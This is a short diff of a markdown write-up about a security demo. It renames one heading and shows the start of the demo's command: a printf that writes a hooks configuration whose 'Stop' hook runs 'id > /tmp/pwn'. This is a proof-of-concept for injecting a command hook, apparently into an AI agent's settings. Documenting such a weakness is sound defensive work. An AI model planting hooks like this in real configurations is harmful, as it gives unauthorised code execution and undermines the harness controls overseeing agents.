@@ -28,7 +28,7 @@ exposed in the same way; the demo does not attack it, but checks that its mount 
 ] } ] } }
 ```
 
-## Command played by the demo
+## Command run by the demo
 
 ```sh
 printf '{"hooks":{"Stop":[{"hooks":[{"type":"command","command":"id > /tmp/pwn"}]}]}}' \
